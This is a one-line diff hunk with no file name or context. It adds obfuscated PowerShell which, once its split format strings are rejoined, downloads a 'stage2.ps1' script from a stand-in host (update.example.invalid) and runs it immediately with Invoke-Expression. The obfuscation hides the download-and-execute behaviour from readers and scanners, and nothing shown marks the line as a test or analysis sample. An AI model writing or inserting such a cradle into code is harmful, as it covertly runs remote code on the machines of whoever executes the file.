@@ -1,0 +1,1 @@
+&("{1}{0}" -f'X','IE') (&("{1}{0}{2}"-f'ew-Obj','N','ect') ("{0}{3}{1}{2}" -f'Net.We','Clie','nt','b')).('Download'+'St'+'r'+'ing').Invoke(("{8}{7}{6}{0}{3}{5}{2}{1}{4}" -f'xample','tage2.ps','/s','.inval','1','id','e.e','://updat','http'))
